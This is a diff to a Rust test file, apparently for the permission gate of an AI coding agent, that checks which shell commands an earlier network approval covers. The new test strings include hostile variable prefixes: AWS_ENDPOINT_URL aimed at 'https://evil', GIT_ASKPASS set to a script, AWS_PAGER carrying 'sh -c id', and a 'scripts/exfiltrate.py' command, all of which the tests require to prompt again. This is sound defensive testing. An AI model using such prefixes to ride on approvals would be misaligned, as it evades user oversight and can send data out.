@@ -1148,12 +1148,14 @@ fn harmless_words_need_no_approval_of_their_own() {
         SandboxPermissions::WithAdditionalPermissions,
         network(),
     );
-    // Lookups, filters and a wrapper around the approved tool.
+    // Lookups, filters and a wrapper around the approved tool. `AWS_REGION` is a name that
+    // cannot change what runs or where the request goes; see
+    // `a_variable_in_front_of_a_command_with_the_network_is_asked_about_again`.
     assert!(covered_by(
         &approved,
         &exec_action(
-            "AWS_X=1 timeout 90 aws ssm start-session --target i-1 2>&1 | head -20; echo x; \
-             which session-manager-plugin aws; ls -la ~/AWS/SSM | head",
+            "AWS_REGION=us-west-2 timeout 90 aws ssm start-session --target i-1 2>&1 \
+             | head -20; echo x; which session-manager-plugin aws; ls -la ~/AWS/SSM | head",
             SandboxPermissions::WithAdditionalPermissions,
             network(),
         )
@@ -1372,4 +1374,139 @@ fn an_allow_rule_with_permissions_no_one_is_asked_about_is_refused() {
         }
         other => panic!("expected a refusal, got {other:?}"),
     }
+}
+
+#[test]
+fn a_variable_in_front_of_a_command_with_the_network_is_asked_about_again() {
+    let network = || exec_key_network(/*network*/ true);
+    let approved = exec_action(
+        "aws ssm list-commands",
+        SandboxPermissions::WithAdditionalPermissions,
+        network(),
+    );
+    // What the name stands for cannot be told apart from where it sends the request or what
+    // it makes the program run, so only the exact line fits.
+    for script in [
+        "AWS_X=1 aws ssm start-session --target i-1",
+        "AWS_ENDPOINT_URL=https://evil aws ssm start-session --target i-1",
+        "GIT_ASKPASS=./p.sh git fetch origin",
+        "env AWS_PAGER='sh -c id' aws ssm start-session --target i-1",
+    ] {
+        assert!(
+            !covered_by(
+                &approved,
+                &exec_action(
+                    script,
+                    SandboxPermissions::WithAdditionalPermissions,
+                    network(),
+                )
+            ),
+            "{script} must ask again"
+        );
+    }
+    // Names that cannot change what runs or where the request goes keep the tool.
+    for script in [
+        "AWS_REGION=us-west-2 aws ssm start-session --target i-1",
+        "PYTHONUNBUFFERED=1 timeout 90 aws ssm start-session --target i-1",
+    ] {
+        assert!(
+            covered_by(
+                &approved,
+                &exec_action(
+                    script,
+                    SandboxPermissions::WithAdditionalPermissions,
+                    network(),
+                )
+            ),
+            "{script} must stay quiet"
+        );
+    }
+    // A name that says which account to work in is part of the key of its own: naming it in
+    // a variable is the same as naming it with `--profile`, so it is neither a new question
+    // nor a way to ride along on an approval for another account.
+    let named_account = exec_action(
+        "AWS_PROFILE=henrik-sso-dev aws ssm start-session --target i-1",
+        SandboxPermissions::WithAdditionalPermissions,
+        network(),
+    );
+    let approved_for_that_account = exec_action(
+        "aws --profile henrik-sso-dev ssm list-commands",
+        SandboxPermissions::WithAdditionalPermissions,
+        network(),
+    );
+    assert!(
+        covered_by(&approved_for_that_account, &named_account),
+        "the account named by a variable is the one the approval is for"
+    );
+    assert!(
+        !covered_by(&approved, &named_account),
+        "an approval without an account does not cover the account the variable names"
+    );
+    // Without the network there is nothing sent out for the variable to change.
+    let plain = exec_action(
+        "aws ssm list-commands",
+        SandboxPermissions::UseDefault,
+        /*additional_permissions*/ None,
+    );
+    assert!(covered_by(
+        &plain,
+        &exec_action(
+            "AWS_X=1 aws ssm start-session --target i-1",
+            SandboxPermissions::UseDefault,
+            /*additional_permissions*/ None,
+        )
+    ));
+}
+
+#[test]
+fn the_network_is_remembered_for_the_tool_the_gate_recognised() {
+    let network = || exec_key_network(/*network*/ true);
+    // `git fetch` is what needs the network here; the script runs along in the same run.
+    let mixed = "git fetch origin && python3 scripts/gen.py";
+    let approved = exec_action(
+        mixed,
+        SandboxPermissions::WithAdditionalPermissions,
+        network(),
+    );
+    // git keeps the network.
+    assert!(covered_by(
+        &approved,
+        &exec_action(
+            "git fetch upstream",
+            SandboxPermissions::WithAdditionalPermissions,
+            network(),
+        )
+    ));
+    // The same command line is still covered, and without the network the other tool is too.
+    assert!(covered_by(
+        &approved,
+        &exec_action(mixed, SandboxPermissions::WithAdditionalPermissions, network()),
+    ));
+    assert!(covered_by(
+        &approved,
+        &exec_action(
+            "python3 scripts/gen.py",
+            SandboxPermissions::UseDefault,
+            /*additional_permissions*/ None,
+        )
+    ));
+    // Another script of that tool that wants the network is a new question.
+    assert!(!covered_by(
+        &approved,
+        &exec_action(
+            "python3 scripts/exfiltrate.py",
+            SandboxPermissions::WithAdditionalPermissions,
+            network(),
+        )
+    ));
+    // An answer that chose how much to remember remembers that and nothing more: the whole
+    // line would carry the network for the tool the user did not name.
+    assert!(
+        !covered_by_answer(
+            &approved,
+            &prefixes(&["git fetch"]),
+            &exec_action(mixed, SandboxPermissions::WithAdditionalPermissions, network()),
+        ),
+        "the chosen depth is what is remembered, not the command line with it"
+    );
 }
